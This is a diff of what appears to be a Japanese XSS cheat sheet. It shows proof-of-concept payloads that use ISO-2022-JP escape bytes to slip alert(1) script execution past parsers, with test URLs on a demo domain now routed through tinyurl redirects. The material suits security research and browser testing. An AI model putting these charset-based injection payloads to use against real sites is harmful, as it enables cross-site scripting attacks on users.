@@ -222,10 +222,11 @@ PoC:
 ```html
 <meta charset=iso-2022-jp><svg o[0x1B](Bnload=alert(1)>
 ```
-* https://vulnerabledoma.in/char_test?body=%3Cmeta%20charset=iso-2022-jp%3E%3Cscript%3Ealert(1)%1B$@%0A%3C/script%3E
-* https://vulnerabledoma.in/char_test?body=%3Cmeta%20charset=iso-2022-jp%3E%3Cscript%3Ealert(1)%1B$B%0A%3C/script%3E
+(※$記号が勝手にエンコードされて意図したとおりに動かないため、$を含む手法でリダイレクトを挟んでいます)
+* [https://vulnerabledoma.in/char_test?body=%3Cmeta%20charset=iso-2022-jp%3E%3Cscript%3Ealert(1)%1B$@%0A%3C/script%3E](https://tinyurl.com/lugwbrm)
+* [https://vulnerabledoma.in/char_test?body=%3Cmeta%20charset=iso-2022-jp%3E%3Cscript%3Ealert(1)%1B$B%0A%3C/script%3E](https://tinyurl.com/lc5l8az)
 * https://vulnerabledoma.in/char_test?body=%3Cmeta%20charset=iso-2022-jp%3E%3Cscript%3Ealert(1)%1B(I%0A%3C/script%3E
-* https://vulnerabledoma.in/char_test?body=%3Cmeta%20charset=iso-2022-jp%3E%3Cscript%3Ealert(1)%1B$@%0D%3C/script%3E
+* [https://vulnerabledoma.in/char_test?body=%3Cmeta%20charset=iso-2022-jp%3E%3Cscript%3Ealert(1)%1B$@%0D%3C/script%3E](https://tinyurl.com/kveysyx)
 ```html
 <meta charset=iso-2022-jp><script>alert(1)[0x1B]$@[0x0A]</script>
 ```
